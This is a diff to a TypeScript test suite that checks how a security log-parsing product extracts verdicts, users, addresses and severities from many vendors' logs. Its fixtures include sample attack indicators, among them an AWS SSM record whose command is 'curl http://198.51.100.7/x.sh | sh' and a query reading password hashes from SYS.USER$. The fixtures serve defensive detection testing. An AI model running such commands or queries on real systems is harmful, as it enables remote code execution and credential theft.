@@ -42,6 +42,7 @@ import fs from "fs";
 import path from "path";
 import { fileURLToPath } from "url";
 import { parseLogLine } from "../server/logParsers";
+import { OUT_OF_BOX_RULES } from "../server/outOfBoxRules";
 
 const ROOT = path.join(path.dirname(fileURLToPath(import.meta.url)), "..");
 
@@ -2595,15 +2596,19 @@ const covered = new Set<string>();
 // NONE of the five biggest EDR products: its category list had been written
 // from an assumption about what the parsers emit that was never checked.
 {
-  // Rule definitions live in the server/rules/packNN-*.ts split of outOfBoxRules.ts.
-  const rulesSrc = [path.join(process.cwd(), "server/outOfBoxRules.ts"),
-    ...fs.readdirSync(path.join(process.cwd(), "server/rules")).filter((f: string) => /^pack\d+.*\.ts$/.test(f)).sort()
-      .map((f: string) => path.join(process.cwd(), "server/rules", f))]
-    .map((p: string) => fs.readFileSync(p, "utf8")).join("\n");
-  const blk = rulesSrc.slice(rulesSrc.indexOf('name: "Endpoint Security Product Blocked Malware"'));
-  const catSrc = /field: "category", operator: "regex", value: "\(\?i\)([^"]+)"/.exec(blk)?.[1] ?? "";
-  const actSrc = /field: "action", operator: "regex", value: "\(\?i\)([^"]+)"/.exec(blk)?.[1] ?? "";
-  ok(!!catSrc && !!actSrc, "3k: the rule's own predicates are readable from source");
+  // The rule OBJECT, not its source text. An earlier version of this block read
+  // the predicate out of the .ts file with a regex, which meant it compared
+  // against the literal characters `\b` rather than the word boundary the engine
+  // actually compiles — so the day someone added an escape to the rule, the test
+  // failed while the rule itself was fine. Reading the exported value cannot
+  // drift from what ships.
+  const rule = (OUT_OF_BOX_RULES as any[]).find((r) => r?.name === "Endpoint Security Product Blocked Malware");
+  const predOf = (field: string) => {
+    const c = rule?.conditions?.find((c: any) => c?.field === field && c?.operator === "regex");
+    return typeof c?.value === "string" ? c.value.replace(/^\(\?i\)/, "") : "";
+  };
+  const catSrc = predOf("category"), actSrc = predOf("action");
+  ok(!!catSrc && !!actSrc, "3k: the rule's own predicates are readable from the shipped rule object");
   const CAT = new RegExp(catSrc, "i"), ACT = new RegExp(actSrc, "i");
 
   const detections: Array<[string, any]> = [
@@ -4513,6 +4518,55 @@ const covered = new Set<string>();
 }
 
 
+// ── 3ax. The extended-syslog template: 896 parsers with no verdict ────────
+// 896 parsers in server/parsers/ are instances of ONE template that read
+// exactly four things from a line — `severity=`, `msg=`, `src=` and a hostname.
+// 893 of them therefore set NO `action` at all and 776 set no `user`. `action`
+// is the field 225 shipped rule predicates key on and `user` is a grouping
+// entity, so an Oracle AVDF database-firewall record stating
+// ACTION_TAKEN=BLOCKED on a CARDHOLDER table arrived with no verdict, no actor,
+// no client address, and at `info` — a blocked PCI query filed as routine.
+//
+// The template's severity regex read only `severity=`, so THREAT_LEVEL / risk
+// _level / priority went unread; its source regex read only `src=`, so
+// client_ip / CLIENT_HOST / remote_addr went unread.
+{
+  const avdf: any = parseLogLine(
+    '2026-08-11T11:40:00Z avdf01 Oracle AVDF: EVENT_NAME=SELECT DB_USER=APP_RO OS_USER=svc_app ' +
+    'CLIENT_HOST=10.4.2.19 TARGET_NAME=PROD_DB OBJECT_NAME=CARDHOLDER ACTION_TAKEN=BLOCKED ' +
+    'POLICY_NAME="PCI Sensitive Data" SQL_TEXT="SELECT pan FROM CARDHOLDER" THREAT_LEVEL=HIGH');
+  ok(avdf?.action != null && /deny|block/i.test(String(avdf.action)),
+    `3ax: a BLOCKED database-firewall action reaches the verdict field (got ${avdf?.action})`);
+  ok(avdf?.user === "APP_RO",
+    `3ax: the database user is the actor (got ${avdf?.user})`);
+  ok(avdf?.sourceIp === "10.4.2.19",
+    `3ax: CLIENT_HOST is read as the source address (got ${avdf?.sourceIp})`);
+  ok(avdf?.level === "warn",
+    `3ax: THREAT_LEVEL=HIGH outranks info (got ${avdf?.level})`);
+
+  // The helpers are EXPLICIT-KEY ONLY and must never infer a verdict from free
+  // text. The Build-45 audit's P1 was a parser inventing security meaning from
+  // an incidental token; the same mistake here would be worse, because it would
+  // apply to 896 sources at once.
+  const noVerdict: any = parseLogLine(
+    "2026-08-11T11:41:00Z avdf01 Oracle AVDF: EVENT_NAME=SELECT DB_USER=APP_RO TARGET_NAME=PROD_DB " +
+    "OBJECT_NAME=ORDERS POLICY_NAME=\"Routine\" THREAT_LEVEL=LOW");
+  ok(noVerdict?.action == null,
+    `3ax: a line that states no outcome gets no invented verdict (got ${noVerdict?.action})`);
+  const prose: any = parseLogLine(
+    "2026-08-11T11:42:00Z avdf01 Oracle AVDF: EVENT_NAME=SELECT DB_USER=APP_RO TARGET_NAME=PROD_DB " +
+    "OBJECT_NAME=ORDERS COMMENT=\"the blocked list was reviewed and access allowed by policy\" THREAT_LEVEL=LOW");
+  ok(prose?.action == null,
+    `3ax: the words "blocked" and "allowed" in free text do not become a verdict (got ${prose?.action})`);
+
+  // A placeholder actor must not become a grouping key.
+  const na: any = parseLogLine(
+    "2026-08-11T11:43:00Z avdf01 Oracle AVDF: EVENT_NAME=SELECT DB_USER=N/A TARGET_NAME=PROD_DB THREAT_LEVEL=LOW");
+  ok(na?.user == null,
+    `3ax: a literal N/A actor is dropped rather than stored as a user (got ${JSON.stringify(na?.user)})`);
+}
+
+
 // ── 3t. The parser defect ledger is a live count, not a remembered one ─────
 // Every confirmed defect is a record in docs/PARSER_DEFECT_LEDGER.json. The
 // counts are DERIVED here rather than written down anywhere, because a hand-
@@ -4547,7 +4601,7 @@ const covered = new Set<string>();
     "3t: every defect carries exactly one of the three statuses");
 
   const OPEN_CEILING = 0;    // may only shrink
-  const FIXED_FLOOR = 60;    // may only grow
+  const FIXED_FLOOR = 73;    // may only grow
   ok(open <= OPEN_CEILING,
     `3t: unfixed confirmed defects ${open} <= ceiling ${OPEN_CEILING} (raise it only when newly-confirmed debt is accepted deliberately)`);
   ok(fixed >= FIXED_FLOOR,
@@ -4565,6 +4619,228 @@ const covered = new Set<string>();
 
   console.log(`\n  defect ledger: ${fixed} fixed, ${open} open, ${dismissed} dismissed ` +
     `(${defects.length} confirmed; ${Math.round((fixed / (fixed + open)) * 100)}% of live defects closed)`);
+}
+
+
+// ── 3ay. A JSON body behind a syslog header ────────────────────────────────
+// A large share of the shared-template sources ship `<header> vendor: {json}`.
+// The template's explicit-key reads all used `key=`, which cannot see
+// `"key":"value"`, so a Fastly WAF record that BLOCKED a SQL injection reached
+// the rule engine at `info` with no verdict and no attacker address.
+{
+  const waf = `2026-08-11T11:15:00Z sigsci-agent fastly-ngwaf: {"timestamp":"2026-08-11T11:15:00Z","siteName":"acme-prod","remoteIP":"203.0.113.9","method":"POST","path":"/api/login","responseCode":406,"tags":["SQLI"],"agentResponseCode":406,"userAgent":"sqlmap/1.7","action":"blocked"}`;
+  const r: any = parseLogLine(waf);
+  ok(/^(?:block|quarantine)/i.test(String(r?.action ?? "")),
+    `3ay: a JSON-bodied WAF block reaches the verdict field (got ${r?.action})`);
+  ok(r?.sourceIp === "203.0.113.9",
+    `3ay: the attacker address is read from a JSON key (got ${r?.sourceIp})`);
+  ok(r?.level !== "info" && r?.level !== "debug",
+    `3ay: a blocked injection does not sit at info (got ${r?.level})`);
+
+  // The same restraint as 3ax, at the JSON spelling: a key whose value SAYS
+  // nothing is not a verdict, and prose is still not a verdict.
+  const vague: any = parseLogLine(`2026-08-11T11:16:00Z host vendor-waf: {"site":"acme","action":"unknown","msg":"request seen"}`);
+  ok(vague?.action === undefined || vague?.action === null || vague?.action === "",
+    `3ay: "unknown" is not an outcome (got ${vague?.action})`);
+  const prose: any = parseLogLine(`2026-08-11T11:17:00Z host vendor-waf: {"site":"acme","msg":"the request was blocked earlier today by a peer"}`);
+  ok(!/^(?:block|quarantine|deny)/i.test(String(prose?.action ?? "")),
+    `3ay: "blocked" inside a JSON message string is prose, not a verdict (got ${prose?.action})`);
+}
+
+
+// ── 3az. Four named products that dropped the field they exist to report ───
+{
+  const bt: any = parseLogLine(`2026-08-11T11:00:00Z pmc01 BeyondTrust Privilege Management: EventType=ProcessLaunch Result=Denied User=ACME\\jrivera Host=WIN-WKS-0442 Application=C:\\Users\\jrivera\\Downloads\\setup.exe PolicyName="Block-Unsigned" Reason="Publisher not trusted"`);
+  ok(/^(?:block|quarantine|deny)/i.test(String(bt?.action ?? "")),
+    `3az: BeyondTrust — a REFUSED privileged launch carries a verdict (got ${bt?.action})`);
+  ok(bt?.hostname === "WIN-WKS-0442",
+    `3az: BeyondTrust — the workstation is the grouping entity (got ${bt?.hostname})`);
+  ok(/Publisher not trusted/.test(String(bt?.message ?? "")),
+    `3az: BeyondTrust — the quoted reason survives (got ${String(bt?.message).slice(0, 60)})`);
+  // The PAM session shape must keep working; it shares this parser.
+  const pam: any = parseLogLine(`2026-08-11T11:02:00Z bt01 BeyondTrust: action=SESSION_START user=jrivera target=PROD-DB01 protocol=RDP client_ip=10.4.2.19`);
+  ok(String(pam?.action ?? "").length > 0 && pam?.user === "jrivera",
+    `3az: BeyondTrust — the PAM session shape is unchanged (action=${pam?.action} user=${pam?.user})`);
+
+  const dam: any = parseLogLine(`2026-08-11T11:45:00Z dam01 McAfee DAM: rule="Privileged Table Access" severity=high db_user=SYS os_user=oracle client_ip=10.4.2.19 db_name=PROD object=SYS.USER$ statement="SELECT name, password FROM SYS.USER$" action=alert`);
+  ok(/dam/i.test(String(dam?.parserUsed ?? "") + String(dam?.source ?? "")),
+    `3az: McAfee DAM — a database record is not claimed by the ePO endpoint parser (got ${dam?.parserUsed})`);
+  ok(dam?.user === "SYS",
+    `3az: McAfee DAM — the database principal is the actor (got ${dam?.user})`);
+  ok(String(dam?.message ?? "").length > "McAfee event".length + 4,
+    `3az: McAfee DAM — the message is not the bare product name (got ${dam?.message})`);
+
+  const orca: any = parseLogLine(JSON.stringify({ orca_score: 9.1, type: "alert",
+    state: { status: "open", severity: "critical" }, asset_name: "prod-web-01", asset_type: "vm",
+    description: "Publicly exposed instance with critical CVE", cve_list: ["CVE-2024-3094"] }));
+  ok(orca?.level === "error" || orca?.level === "critical",
+    `3az: Orca — a CRITICAL finding does not arrive as info (got ${orca?.level})`);
+  ok(orca?.hostname === "prod-web-01",
+    `3az: Orca — the finding is attached to the asset it is about (got ${orca?.hostname})`);
+  ok(/CVE-2024-3094/.test(String(orca?.message ?? "")),
+    `3az: Orca — the CVE reaches the message (got ${orca?.message})`);
+}
+
+
+// ── 3bb. A finding is not a verdict ────────────────────────────────────────
+// Four parsers computed `action` from the record's SEVERITY, and a fifth
+// hardcoded it. AWS Inspector, AWS Macie, GCP Security Command Center, Sumo
+// Logic CSE and Panther are all DETECTION products — they report findings and
+// enforce nothing — so every CRITICAL finding reached the rule engine
+// asserting a block that never happened, and every MEDIUM one asserted that
+// something had been ALLOWED, which is the more dangerous direction: it states
+// a permission as fact. The severity is already in `level`; restating it as a
+// verdict adds nothing and invents one.
+{
+  const noVerdict: Array<[string, string]> = [
+    ["AWS Inspector", JSON.stringify({ findingArn: "arn:aws:inspector2:us-east-1:111122223333:finding/9f2b",
+      type: "PACKAGE_VULNERABILITY", severity: "CRITICAL", status: "ACTIVE",
+      packageVulnerabilityDetails: { vulnerabilityId: "CVE-2024-3094", cvss: [{ baseScore: 10 }] },
+      resources: [{ id: "i-0abc123" }], inspectorScore: 10 })],
+    ["AWS Macie", JSON.stringify({ type: "SensitiveData:S3Object/Multiple",
+      severity: { score: 80, description: "High" },
+      resourcesAffected: { s3Bucket: { name: "corp-finance-exports" } },
+      accountId: "111122223333", region: "us-east-1" })],
+  ];
+  for (const [what, line] of noVerdict) {
+    const r: any = parseLogLine(line);
+    const a = r?.action;
+    ok(a === undefined || a === null || a === "",
+      `3bb: ${what} reports a finding and states no verdict (got ${a})`);
+  }
+  // …and the severity still reaches `level`, so nothing was lost by removing it.
+  const insp: any = parseLogLine(noVerdict[0][1]);
+  ok(insp?.level === "error",
+    `3bb: a CRITICAL Inspector finding is still severe (got ${insp?.level})`);
+  ok(/cvss=10\b/.test(String(insp?.message ?? "")),
+    `3bb: the CVSS reaches the message — v2 names it baseScore, and only "score" was read (got ${insp?.message})`);
+  ok(insp?.hostname === "i-0abc123",
+    `3bb: the finding is attached to the instance it is about (got ${insp?.hostname})`);
+}
+
+
+// ── 3bc. Findings claimed by the wrong product ─────────────────────────────
+// Both gates keyed on the shared vocabulary of security findings rather than
+// on anything identifying the product, so a record was relabelled with a
+// vendor name that had nothing to do with it.
+{
+  const det: any = parseLogLine(JSON.stringify({ detective: true,
+    graphArn: "arn:aws:detective:us-east-1:111122223333:graph/9f2b", findingId: "f-88213",
+    entityType: "IAM_USER", entityValue: "jrivera", severity: "HIGH",
+    summary: "Unusual API call volume from a new geolocation" }));
+  ok(String(det?.source ?? "").toLowerCase().includes("detective"),
+    `3bc: an AWS Detective finding is not filed as IAM Access Analyzer (got ${det?.source})`);
+  ok(det?.user === "jrivera",
+    `3bc: the entity the Detective finding is ABOUT becomes the subject (got ${det?.user})`);
+
+  const acu: any = parseLogLine(JSON.stringify({ acunetix: true, scan_id: "9f2b",
+    target: "https://app.acme.com", vuln_id: "88213", affects_url: "/api/login",
+    severity: "high", vt_name: "SQL Injection", cvss_score: 9.8, status: "open" }));
+  ok(String(acu?.source ?? "").toLowerCase().includes("acunetix"),
+    `3bc: an Acunetix DAST finding is not filed as Rapid7 InsightVM (got ${acu?.source})`);
+  ok(/SQL Injection/i.test(String(acu?.message ?? "")),
+    `3bc: the vulnerability is named (got ${acu?.message})`);
+  ok(acu?.level === "error",
+    `3bc: CVSS 9.8 outranks the scanner's own top severity band (got ${acu?.level})`);
+  // Rapid7's own records must still route to Rapid7.
+  const r7: any = parseLogLine(JSON.stringify({ insightvm_version: "3.2.1", asset_id: "v1" }));
+  ok(String(r7?.parserUsed ?? "").includes("Rapid7"),
+    `3bc: a genuine InsightVM record is unaffected (got ${r7?.parserUsed})`);
+}
+
+
+// ── 3bd. Four more products that dropped their own subject ─────────────────
+{
+  const acf2: any = parseLogLine("2026-08-11T12:00:00Z MVS1 ACF2: ACF01004 LOGONID=JRIVERA ACCESS DENIED RESOURCE=PAYROLL.MASTER TYPE=DATASET REASON=INSUFFICIENT-AUTHORITY TERMINAL=TSO0442");
+  ok(/^(?:block|deny)/i.test(String(acf2?.action ?? "")),
+    `3bd: ACF2 — a REFUSED dataset access carries a verdict (got ${acf2?.action})`);
+  ok(acf2?.user === "JRIVERA",
+    `3bd: ACF2 — LOGONID is the mainframe principal (got ${acf2?.user})`);
+  ok(acf2?.level !== "info" && acf2?.level !== "debug",
+    `3bd: ACF2 — a refusal does not sit at info (got ${acf2?.level})`);
+  // The phrase read is confined to ACF2. The GLOBAL helper must still refuse
+  // to read a verdict out of prose, or the same latitude reaches 896 sources.
+  const prose: any = parseLogLine("2026-08-11T12:00:00Z host somevendor-syslog: the request was denied by an upstream peer earlier today");
+  ok(!/^(?:block|deny)/i.test(String(prose?.action ?? "")),
+    `3bd: "denied" in another vendor's prose is still not a verdict (got ${prose?.action})`);
+
+  const ssm: any = parseLogLine(JSON.stringify({ eventTime: "2026-08-11T12:00:00Z", awsRegion: "us-east-1",
+    eventSource: "ssm.amazonaws.com", eventName: "SendCommand", sourceIPAddress: "203.0.113.44",
+    userIdentity: { type: "IAMUser", arn: "arn:aws:iam::111122223333:user/jrivera", userName: "jrivera" },
+    recipientAccountId: "111122223333",
+    requestParameters: { documentName: "AWS-RunShellScript", instanceIds: ["i-0abc123"],
+      parameters: { commands: ["curl http://198.51.100.7/x.sh | sh"] } } }));
+  ok(/AWS-RunShellScript/.test(String(ssm?.message ?? "")) && /i-0abc123/.test(String(ssm?.message ?? "")),
+    `3bd: SSM — remote command execution names its document and its target (got ${ssm?.message})`);
+  // The command STRING is caller-supplied free text and people pass secrets
+  // through it. Naming the document and the instance says what happened
+  // without lifting an arbitrary value into the message.
+  ok(!/198\.51\.100\.7|curl /.test(String(ssm?.message ?? "")),
+    `3bd: SSM — the caller-supplied command body is deliberately not surfaced (got ${ssm?.message})`);
+
+  const scp: any = parseLogLine(JSON.stringify({ eventTime: "2026-08-11T12:00:00Z", awsRegion: "us-east-1",
+    eventSource: "organizations.amazonaws.com", eventName: "DetachPolicy", sourceIPAddress: "203.0.113.44",
+    userIdentity: { type: "IAMUser", arn: "arn:aws:iam::111122223333:user/jrivera", userName: "jrivera" },
+    recipientAccountId: "111122223333", requestParameters: { policyId: "p-scpdeny01", targetId: "ou-prod-1234" } }));
+  ok(/p-scpdeny01/.test(String(scp?.message ?? "")) && /ou-prod-1234/.test(String(scp?.message ?? "")),
+    `3bd: Organizations — a detached SCP names the guardrail and what it came off (got ${scp?.message})`);
+
+  const bec: any = parseLogLine(JSON.stringify({ threatId: "9f2b", subject: "Urgent: Wire transfer approval",
+    fromAddress: "ceo@acme-corp.example", recipients: ["cfo@acme.com"],
+    attackType: "Business Email Compromise", attackStrategy: "Impersonation: External Party",
+    receivedTime: "2026-08-11T12:00:00Z", remediationStatus: "Auto-Remediated", severity: "high" }));
+  ok(String(bec?.source ?? "").toLowerCase().includes("abnormal"),
+    `3bd: Abnormal — the vendor's own fromAddress/recipients spelling is recognised (got ${bec?.source})`);
+  ok(bec?.user === "cfo@acme.com" && /Impersonation/.test(String(bec?.message ?? "")),
+    `3bd: Abnormal — the target and the attack strategy survive (user=${bec?.user})`);
+}
+
+
+// ── 3ba. Event time, not ingest time ───────────────────────────────────────
+// 355 parser bodies write `timestamp: new Date()`. That LOOKS like every one of
+// them stamps ingest time and discards the event's own — which would silently
+// re-order the timeline an analyst reads. It is not what happens: the dispatch
+// layer supplies the extracted event time. This scan holds that true, because
+// the day it stops being true, 355 parsers break at once and nothing else in
+// the suite would notice.
+{
+  const dir = path.join(process.cwd(), "tests/fixtures/parser-corpus");
+  const corpusLines: string[] = [];
+  for (const f of fs.readdirSync(dir)) {
+    if (!f.endsWith(".json")) continue;
+    let j: any; try { j = JSON.parse(fs.readFileSync(path.join(dir, f), "utf8")); } catch { continue; }
+    for (const c of (Array.isArray(j) ? j : (j.cases || j.lines || []))) {
+      const l = typeof c === "string" ? c : c?.line;
+      if (typeof l === "string" && l.trim()) corpusLines.push(l);
+    }
+  }
+  const ISO = /\b(\d{4}-\d{2}-\d{2}[T ]\d{2}:\d{2}:\d{2}(?:\.\d+)?(?:Z|[+-]\d{2}:?\d{2})?)\b/;
+  const now = Date.now();
+  let probed = 0;
+  const offenders = new Map<string, number>();
+  for (const l of corpusLines) {
+    const m = ISO.exec(l);
+    if (!m) continue;
+    const want = Date.parse(m[1]);
+    if (!Number.isFinite(want)) continue;
+    // If the line's own time is close to now, ingest-stamping is indistinguishable.
+    if (Math.abs(now - want) < 6 * 3600 * 1000) continue;
+    let r: any;
+    try { r = parseLogLine(l); } catch { continue; }
+    const pu = String(r?.parserUsed ?? "");
+    if (!pu || pu === "raw" || pu === "error") continue;
+    probed++;
+    const got = Date.parse(new Date(r.timestamp).toISOString());
+    if (Math.abs(got - want) <= 2000) continue;          // event time honoured
+    if (Math.abs(got - now) > 10 * 60 * 1000) continue;  // some third time — a different bug
+    offenders.set(pu, (offenders.get(pu) ?? 0) + 1);
+  }
+  // Vacuity guard: a scan that probed nothing must fail, not pass quietly.
+  ok(probed >= 200,
+    `3ba: the event-time scan actually ran (probed ${probed} records carrying an unambiguous event time)`);
+  ok(offenders.size === 0,
+    `3ba: no parser replaces the event's own time with ingest time (${[...offenders.keys()].slice(0, 6).join(", ")})`);
+  console.log(`\n  event time: ${probed} dated records probed, ${offenders.size} parsers ingest-stamping`);
 }
 
 console.log(`\n${passed} passed, ${failed} failed`);
